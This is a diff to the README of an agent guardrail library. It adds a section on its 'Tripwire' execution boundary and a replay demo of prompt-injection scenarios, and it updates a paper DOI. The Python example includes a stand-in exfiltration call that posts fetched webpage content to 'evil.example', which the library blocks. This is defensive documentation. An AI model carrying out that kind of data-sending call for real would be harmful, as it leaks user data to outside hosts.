@@ -13,6 +13,35 @@ pip install guardrail-middleware[fastapi]   # + FastAPI/Starlette middleware
 
 Measured latency (Python 3.12, x86_64, no audit log, local benchmark): `evaluate()` p50 0.08 ms, p95 0.12 ms, p99 0.16 ms over 5,000 calls; `evaluate_plan()` on a 10-step plan p50 1.6 ms, p95 1.9 ms over 1,000 calls. Your numbers will differ; measure on your hardware.
 
+## New in v0.3.0: Tripwire + `guardrail replay`
+
+Monitoring detects. Tripwire blocks before execution.
+
+```bash
+pip install guardrail-middleware
+guardrail replay
+```
+
+Runs 20 author-constructed prompt-injection and agent-drift scenarios twice, monitor-only vs fail-closed, in one terminal screen. No API key, no network, deterministic. 15 attacks blocked pre-execution, 5 benign controls allowed, SHA-256 audit chain verified. `--json` for CI.
+
+One line turns any tool function into an execution boundary:
+
+```python
+from guardrail_middleware import TripwireSession, tripwire
+
+@tripwire(role="source", trust="untrusted")
+def fetch_webpage(url): ...
+
+@tripwire(role="sink", capability="network_egress")
+def http_post(url, body): ...   # never runs if tainted data reaches it
+
+with TripwireSession():
+    page = fetch_webpage("https://example.com")
+    http_post("https://evil.example", body=page)  # raises GuardrailBlockedError
+```
+
+**What this does not solve:** Tripwire does not fix model alignment, prevent misconfigured cloud networking, or claim it would have stopped any specific incident. It enforces a deterministic, fail-closed tool boundary when an agent is hijacked or drifts. Taint is tracked at session-step and value level; it does not follow data through arbitrary model transformations.
+
 ## Quick start: framework-agnostic
 
 ```python
@@ -194,7 +223,7 @@ pytest                        # 63 tests: engine, detectors, plan validation, pe
 ## Papers
 
 - Niraj Sanjay Karnawat, Ayush Patil, Kunal Chaudhari. *GuardRail: Runtime Action Authorization and Behavioral Safety for Agentic AI Systems.* Zenodo, 2026. https://doi.org/10.5281/zenodo.24466955
-- Niraj Sanjay Karnawat. *GuardHarness: A Live, Margin-Preserving Enforcement Gate for Self-Improving Agent Harnesses.* Zenodo, 2026. https://doi.org/10.5281/zenodo.24412247. Related work: the same allow / escalate / block discipline applied to agents that rewrite their own harness.
+- Niraj Sanjay Karnawat. *GuardHarness: A Live, Margin-Preserving Enforcement Gate for Self-Improving Agent Harnesses.* Zenodo, 2026. https://doi.org/10.5281/zenodo.25053037. Related work: the same allow / escalate / block discipline applied to agents that rewrite their own harness.
 
 ## Migration notes: 0.1.x to 0.2.0
 
